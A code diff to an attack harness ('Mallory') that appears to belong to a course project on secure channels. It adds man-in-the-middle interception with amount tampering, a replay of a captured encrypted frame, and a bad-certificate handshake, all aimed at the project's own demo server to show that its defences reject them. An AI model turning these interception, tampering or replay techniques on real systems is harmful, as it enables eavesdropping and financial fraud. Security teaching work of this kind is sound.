@@ -1,10 +1,23 @@
-﻿
-"""Mallory attack harness: A1 man-in-the-middle demonstration."""
+"""Mallory attack harness.
+
+    A1 (man in the middle, --weak unsigned-handshake on server and member):
+        python -m treasury.mallory --attack A1 --weak unsigned-handshake [--change-amount 9999]
+        --change-amount: Mallory changes the amount of every "spend" request she forwards. The
+        member's signature no longer matches, so the server rejects it: she can read but not change.
+    Replayed frame (capture 6_replayed_frame, secure programs, no --weak):
+        python -m treasury.mallory --attack replay
+        Mallory relays the bytes unchanged, keeps M1's first encrypted frame (nonce counter 0)
+        and sends it to the server a second time. The server closes the connection.
+    Refused certificates (M1 "show live"):
+        python -m treasury.mallory --attack bad-cert --cert runtime/data/public/bad_wrong_name.cert.json
+        Mallory opens a handshake to the server with that certificate; the server refuses it.
+"""
 
 import argparse
 import json
 import socket
 import threading
+import time
 
 from cryptography.hazmat.primitives.asymmetric import ec
 
@@ -20,7 +33,31 @@ from .config import (
 from .logging_utils import get_logger
 
 
-def forward_messages(source, destination, direction, log):
+def short(value) -> str:
+    """JSON with long hex values cut to their first 8 digits, for one-line logs."""
+    def cut(v):
+        if isinstance(v, dict):
+            return {k: cut(x) for k, x in v.items()}
+        if isinstance(v, list):
+            return [cut(x) for x in v]
+        if isinstance(v, str) and len(v) > 16:
+            return v[:8] + ".."
+        return v
+    return json.dumps(cut(value))
+
+
+def change_request(message, new_amount, log):
+    """A1: change the amount of a signed spend request, keeping the member's signature."""
+    if (new_amount is not None and message.get("type") == "request"
+            and message.get("op") == "spend" and isinstance(message.get("body"), dict)):
+        old = message["body"].get("amount")
+        message = dict(message, body=dict(message["body"], amount=new_amount))
+        log.info("CHANGED request seq %s spend: amount %s -> %s, kept M's signature sig=%s",
+                 message.get("seq"), old, new_amount, str(message.get("sig"))[:8])
+    return message
+
+
+def forward_messages(source, destination, direction, log, new_amount=None):
     """Decrypt, log and re-encrypt messages between the two connections."""
     try:
         while True:
@@ -28,7 +65,9 @@ def forward_messages(source, destination, direction, log):
             if message is None:
                 break
 
-            log.info("INTERCEPTED %s: %s", direction, json.dumps(message))
+            log.info("INTERCEPTED %s: %s", direction, short(message))
+            if direction == "MEMBER -> SERVER":
+                message = change_request(message, new_amount, log)
             destination.send(message)
 
     except Exception as exc:
@@ -40,7 +79,7 @@ def forward_messages(source, destination, direction, log):
             pass
 
 
-def handle_member(member_sock, address, host, server_port, weak, log):
+def handle_member(member_sock, address, host, server_port, weak, log, new_amount=None):
     server_sock = None
     member_leg = None
     server_leg = None
@@ -62,7 +101,7 @@ def handle_member(member_sock, address, host, server_port, weak, log):
         member_name = member_cert["name"]
         X_member = member_hello["X"]
 
-        log.info("Intercepted member certificate and X.")
+        log.info("Intercepted %s's certificate and X=%s", member_name, X_member[:8])
 
         # Load the real server certificate. The member will still verify it.
         server_cert = json.loads(
@@ -116,6 +155,8 @@ def handle_member(member_sock, address, host, server_port, weak, log):
             server_sock,
             {"cert": member_cert, "X": X_fake},
         )
+        log.info("sent the server %s's certificate with MY X=%s (not %s); sent %s MY Y=%s",
+                 member_name, X_fake[:8], X_member[:8], member_name, Y_fake[:8])
 
         server_hello = channel.recv_json(server_sock)
         if not isinstance(server_hello, dict):
@@ -158,7 +199,7 @@ def handle_member(member_sock, address, host, server_port, weak, log):
         # Forward in both directions, decrypting and re-encrypting.
         t1 = threading.Thread(
             target=forward_messages,
-            args=(member_leg, server_leg, "MEMBER -> SERVER", log),
+            args=(member_leg, server_leg, "MEMBER -> SERVER", log, new_amount),
             daemon=True,
         )
         t2 = threading.Thread(
@@ -184,7 +225,90 @@ def handle_member(member_sock, address, host, server_port, weak, log):
                     pass
 
 
-def run_a1(host, server_port, listen_port, weak, log):
+def relay_and_replay(member_sock, address, host, server_port, log):
+    """Capture 6: relay raw bytes; resend the member's first encrypted frame (counter 0) once."""
+    server_sock = None
+    try:
+        server_sock = socket.create_connection((host, server_port), timeout=10)
+        log.info("Member connected from %s:%d; relaying bytes unchanged to the server", *address)
+
+        def server_to_member():
+            try:
+                while True:
+                    data = server_sock.recv(65536)
+                    if not data:
+                        break
+                    member_sock.sendall(data)
+            except OSError:
+                pass
+            log.info("server closed the connection")
+            try:
+                member_sock.close()
+            except OSError:
+                pass
+
+        threading.Thread(target=server_to_member, daemon=True).start()
+        count = 0
+        while True:
+            header = channel.recv_exact(member_sock, 4)
+            if not header:
+                break
+            length = int.from_bytes(header, "big")
+            frame = channel.recv_exact(member_sock, length)
+            server_sock.sendall(header + frame)
+            count += 1
+            if count <= 3:
+                log.info("handshake message %d from member forwarded (%d bytes, in clear)", count, length)
+            elif count == 4:
+                counter = int.from_bytes(frame[:12], "big")
+                log.info("captured encrypted frame: nonce counter=%d, %d bytes, ciphertext=%s",
+                         counter, length, frame[12:20].hex())
+                time.sleep(0.5)
+                server_sock.sendall(header + frame)
+                log.info("REPLAYED the same frame (nonce counter=%d again) to the server", counter)
+            else:
+                log.info("encrypted frame forwarded: nonce counter=%d", int.from_bytes(frame[:12], "big"))
+    except Exception as exc:
+        log.info("relay stopped: %s", exc)
+    finally:
+        for s in (member_sock, server_sock):
+            if s is not None:
+                try:
+                    s.close()
+                except OSError:
+                    pass
+
+
+def run_replay(host, server_port, listen_port, log):
+    with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as listener:
+        listener.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        listener.bind((host, listen_port))
+        listener.listen()
+        log.info("Mallory listening on %s:%d (replay), forwarding to %s:%d", host, listen_port, host, server_port)
+        while True:
+            member_sock, address = listener.accept()
+            threading.Thread(target=relay_and_replay, args=(member_sock, address, host, server_port, log),
+                             daemon=True).start()
+
+
+def send_bad_certificate(host, server_port, cert_path, log):
+    """Start a handshake with the server using a bad certificate and report what happens."""
+    cert = json.loads(open(cert_path, encoding="utf-8").read())
+    log.info("sending handshake with certificate %s: name=%s group=%s", cert_path, cert.get("name"), cert.get("group"))
+    with socket.create_connection((host, server_port), timeout=10) as sock:
+        X = channel._public_point_hex(channel.generate_p256_keypair())
+        channel.send_json(sock, {"cert": cert, "X": X})
+        try:
+            reply = channel.recv_json(sock)
+        except Exception:
+            reply = None
+    if reply is None:
+        log.info("server closed the connection: certificate REFUSED")
+    else:
+        log.info("server ACCEPTED the certificate and answered with Y=%s", str(reply.get("Y"))[:8])
+
+
+def run_a1(host, server_port, listen_port, weak, log, new_amount=None):
     with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as listener:
         listener.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
         listener.bind((host, listen_port))
@@ -204,6 +328,7 @@ def run_a1(host, server_port, listen_port, weak, log):
                     server_port,
                     weak,
                     log,
+                    new_amount,
                 ),
                 daemon=True,
             ).start()
@@ -216,18 +341,21 @@ def main():
     parser.add_argument(
         "--attack",
         required=True,
-        choices=["A1", "A2", "A3", "A4", "A5", "A6", "A7"],
+        choices=["A1", "A2", "A3", "A4", "A5", "A6", "A7", "replay", "bad-cert"],
     )
     parser.add_argument(
         "--weak",
         action="append",
-        required=True,
+        default=[],
         choices=sorted(WEAKNESS_NAMES),
         help="Repeat for multiple weaknesses.",
     )
     parser.add_argument("--host", default=HOST)
     parser.add_argument("--server-port", type=int, default=SERVER_PORT)
     parser.add_argument("--listen-port", type=int, default=MALLORY_PORT)
+    parser.add_argument("--change-amount", type=int, default=None,
+                        help="A1: change the amount of every spend request Mallory forwards")
+    parser.add_argument("--cert", help="bad-cert: the certificate file to present to the server")
 
     args = parser.parse_args()
     validate_group()
@@ -245,7 +373,14 @@ def main():
             args.listen_port,
             weak,
             log,
+            args.change_amount,
         )
+    elif args.attack == "replay":
+        run_replay(args.host, args.server_port, args.listen_port, log)
+    elif args.attack == "bad-cert":
+        if not args.cert:
+            parser.error("bad-cert needs --cert FILE")
+        send_bad_certificate(args.host, args.server_port, args.cert, log)
     else:
         log.error(
             "Attack %s is not implemented in this Mallory module yet.",
